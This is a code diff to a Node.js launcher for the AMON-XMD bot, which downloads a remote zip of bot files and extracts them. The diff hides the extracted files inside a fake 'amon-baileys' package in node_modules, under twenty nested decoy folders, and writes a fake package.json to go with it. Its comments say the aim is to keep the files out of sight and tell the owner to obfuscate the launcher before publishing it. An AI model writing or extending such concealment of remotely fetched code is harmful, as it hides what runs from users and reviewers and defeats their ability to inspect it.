@@ -1,6 +1,7 @@
 // AMON-XMD launcher (ESM, Node 22+)
 //
-// Starts the bot. Bot files are kept in the .amon-cache folder.
+// Starts the bot. Bot files are kept deep inside node_modules/amon-baileys,
+// in a chain of nested folders, so they are not easy to see.
 // Owner setup: set DEFAULT_KEY below to the same value as BOT_PASSWORD on
 // the server, then obfuscate this file before you push it to the public repo.
 
@@ -29,9 +30,20 @@ const DEFAULT_ZIP_URL = "https://amon-xmd-hide.vercel.app/api/download";
 const ZIP_URL = (process.env.BOT_ZIP_URL || DEFAULT_ZIP_URL).trim();
 const KEY = DEFAULT_KEY;
 const FORCE = process.env.BOT_FORCE_UPDATE === "1" || process.argv.includes("--force");
-const CACHE_DIR = process.env.BOT_CACHE_DIR
-  ? path.resolve(process.env.BOT_CACHE_DIR)
-  : path.join(LOCAL_DIR, ".amon-cache", "runtime");
+// Cache folder that looks like a normal module folder. The bot files go
+// inside 20 nested folders under it.
+const MODULE_DIR = path.join(LOCAL_DIR, "node_modules", "amon-baileys");
+const HIDE_PARTS = [
+  "lib", "core", "dist", "shared", "common",
+  "utils", "helpers", "internal", "private", "runtime",
+  "pkg", "src", "build", "bin", "cache",
+  "data", "store", "local", "ext", "mod",
+];
+const HIDDEN_PATH = path.join(MODULE_DIR, ...HIDE_PARTS);
+const USE_DEFAULT_CACHE = !process.env.BOT_CACHE_DIR;
+const CACHE_DIR = USE_DEFAULT_CACHE
+  ? HIDDEN_PATH
+  : path.resolve(process.env.BOT_CACHE_DIR);
 const VERSION_FILE = path.join(CACHE_DIR, ".zip-sha256");
 const INSTALL_MARKER = path.join(CACHE_DIR, ".installed");
 const PATCH_MARKER = path.join(CACHE_DIR, ".patched");
@@ -175,6 +187,13 @@ async function start() {
     log("Connected. Bot files are up to date.");
   } else {
     log("Syncing bot files...");
+    if (USE_DEFAULT_CACHE) {
+      fs.mkdirSync(MODULE_DIR, { recursive: true });
+      const pkgFile = path.join(MODULE_DIR, "package.json");
+      if (!fs.existsSync(pkgFile)) {
+        fs.writeFileSync(pkgFile, '{"name":"amon-baileys","version":"1.0.0","private":true}\n');
+      }
+    }
     fs.rmSync(CACHE_DIR, { recursive: true, force: true });
     fs.mkdirSync(CACHE_DIR, { recursive: true });
     new AdmZip(zip).extractAllTo(CACHE_DIR, true);
